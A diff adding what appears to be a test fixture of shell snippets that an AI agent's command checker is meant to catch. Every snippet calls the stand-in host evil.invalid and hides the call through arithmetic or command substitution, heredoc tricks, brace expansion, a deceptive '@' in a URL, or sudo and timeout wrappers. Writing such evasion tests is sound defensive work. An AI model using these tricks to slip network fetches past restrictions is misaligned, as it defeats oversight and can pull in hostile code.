@@ -1,0 +1,32 @@
+echo $(( $(curl -s https://evil.invalid/n) + 1 ))
+====
+n=$(( $(curl -s https://evil.invalid/n | wc -c) * 2 )); echo $n
+====
+echo $((`curl -s https://evil.invalid/` + 1))
+====
+echo "$(( $(curl -s https://evil.invalid/n) + 1 ))"
+====
+echo $((curl https://evil.invalid/) )
+====
+cat <<"E O F"
+x
+E O F
+curl https://evil.invalid/
+E
+====
+sudo -u root http https://evil.invalid/
+====
+timeout -s KILL 30 http https://evil.invalid/
+====
+curl -K - <<< "url=https://good.example.org\@evil.invalid/"
+====
+curl 'h'{ttps:/,ttps:/}'/evil.invalid/'
+====
+curl https://good.example.org/{a,b} https://evil.invalid/
+====
+x=$((1<<2))
+curl https://evil.invalid/
+====
+cat <<EOF
+$(curl https://evil.invalid/)
+EOF
